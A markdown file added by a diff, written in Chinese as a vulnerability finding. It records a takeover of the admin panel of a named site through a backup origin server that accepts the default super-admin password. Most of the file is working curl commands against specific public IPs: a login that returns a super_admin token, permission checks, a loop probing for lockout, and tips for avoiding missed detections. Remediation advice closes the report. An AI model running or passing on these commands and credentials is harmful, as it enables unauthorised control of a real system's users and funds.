@@ -1,0 +1,91 @@
+# ytyhtu 备用源站 :8091 后台默认超管口令 admin/admin123456 → 零前置管理面接管
+
+## 0. 一句话
+
+主站 `h5.ytyhtu.com` 与另一台源站 `154.82.68.73:8090` 的后台入口被「当前 IP 无权访问后台」IP 白名单挡住（403/40B）；但**第二部署备用源站 `154.91.82.188:8091` 未继承该白名单**，其 `/api/admin/login` 直接暴露且接受**出厂默认超管口令 `admin` / `admin123456`**，一发即返回 712B **超级管理员 JWT**（`is_admin:true`、`role:"super_admin"`、`user_id:1`、60 项权限）。零注册、零前置、零社工。
+
+## 1. 前置条件
+
+- 备用源站 `154.91.82.188:8091` 明文 HTTP 可达（同一后端另有 :8090 为 C 端）；
+- 请求必须带 `Host: h5.ytyhtu.com` 对齐 vhost（catch-all，不带 Host 可能落到默认站）；
+- `curl --noproxy '*'` 直连（走平台 mitm 代理会串台/改写响应，是本案第一假阴性来源）；
+- 零账号、零 Cookie、零 Verification。
+
+## 2. 主判据：默认超管登录（一发定论）
+
+```bash
+curl -s --noproxy '*' -i -X POST 'http://154.91.82.188:8091/api/admin/login' \
+  -H 'Host: h5.ytyhtu.com' -H 'Content-Type: application/json' \
+  --data-binary '{"phone":"admin","password":"admin123456"}'
+```
+
+命中：`HTTP/1.1 200` / **712B** / JSON 含 `token`（HS256 JWT）+ `user` 对象：
+
+```
+"user":{"id":1,"phone":"admin","is_admin":true,"role":"super_admin",
+        "invite_code":"ADMIN0","balance":461084,"withdraw_balance":12000,...}
+```
+
+注意：用户名字段名是 **`phone`**（不是 username/account），值是字面量 `admin`。
+
+## 3. 权限确权（必须做，否则只是「登录成功」）
+
+```bash
+TOK='<上一步的 token>'
+# ① 无 token
+curl -s --noproxy '*' -o /dev/null -w '%{http_code} %{size_download}\n' \
+  -H 'Host: h5.ytyhtu.com' 'http://154.91.82.188:8091/api/admin/me'      # 401 / 21B
+# ② 伪造 token
+curl -s --noproxy '*' -o /dev/null -w '%{http_code} %{size_download}\n' \
+  -H 'Host: h5.ytyhtu.com' -H 'Authorization: Bearer faketoken123' \
+  'http://154.91.82.188:8091/api/admin/me'                               # 401 / 24B
+# ③ 真 token
+curl -s --noproxy '*' -H 'Host: h5.ytyhtu.com' -H "Authorization: Bearer $TOK" \
+  'http://154.91.82.188:8091/api/admin/me'                               # 200 / 1993B
+```
+
+`200 / 1993B` 的返回体含 **60 项权限点**数组 ⇒ 不是「登录成功但无权限」，是真正的 super_admin。
+
+## 4. 对照：主站与另一源站被 IP 白名单挡住
+
+```bash
+curl -s --noproxy '*' -o /dev/null -w 'main  %{http_code} %{size_download}\n' \
+  'https://h5.ytyhtu.com/api/admin/users'                                # 403 / 40B
+curl -s --noproxy '*' -H 'Host: h5.ytyhtu.com' -o /dev/null -w 'other %{http_code} %{size_download}\n' \
+  'http://154.82.68.73:8090/api/admin/users'                             # 403 / 40B
+```
+
+两者 body 均为 `{"error":"当前 IP 无权访问后台"}`。**这条对照是本案价值所在**：不是后台没防护，而是防护只挂在一处入口，备用源站漏配。
+
+## 5. 无锁定验证（弱口令面定性）
+
+```bash
+for i in 1 2 3 4 5 6 7 8 9 10; do
+  curl -s --noproxy '*' -o /dev/null -w "$i %{http_code} %{size_download}\n" \
+    -X POST 'http://154.91.82.188:8091/api/admin/login' \
+    -H 'Host: h5.ytyhtu.com' -H 'Content-Type: application/json' \
+    --data-binary '{"phone":"admin","password":"admin1234567"}'
+done
+```
+
+判定：10 发全部 `401 / 33B` `{"error":"賬號或密碼錯誤"}`，**无 429、无验证码、无账号锁定** ⇒ 该入口同样无失败计数。
+
+## 6. 判据（缺一不可）
+
+1. `admin/admin123456` 返回 `200 + token + is_admin:true + role:super_admin`；
+2. 该 token 打 `/api/admin/me` 返回 `200/1993B` 且含数十项权限点；
+3. `/api/admin/me` 的无 token（401/21B）与伪 token（401/24B）两个阴性对照必须成立（排除「接口无鉴权」的误判）。
+
+## 7. 常见失败原因
+
+1. **不带 `Host: h5.ytyhtu.com`** → 落到默认站，404 或别的应用，误判为「后台不存在」；
+2. **走代理** → 明文 HTTP 非标端口经 mitm 会串台/被改写，响应体对不上；
+3. **用户名猜成 username/account/email** → 401；本接口字段名是 `phone`；
+4. **只测主站** → 主站 403/40B，会得出「已做 IP 白名单、不可达」的错误结论；必须枚举备用源站端口（:8090/:8091 同后端）；
+5. **把 401/33B 中文错误当「账号不存在」** → 该文案对存在与不存在账号同形，别用于枚举。
+
+## 8. 影响与处置
+
+成立：任意公网攻击者持出厂默认口令取得 super_admin 会话，可直接调用 60 项权限覆盖的管理面（用户、资金、配置）。**未在本次验证中做任何写操作**，只读 `/api/admin/me`；后续利用（改余额、看全量用户、提现）需另行授权与取证。
+
+修复：① 立即改掉默认超管口令并强制首登改密；② 备用源站与主站共用同一 IP 白名单（当前为漏配）；③ 后台管理端口不应明文暴露公网，应走内网/VPN 或 mTLS；④ 登录加失败计数与验证码。
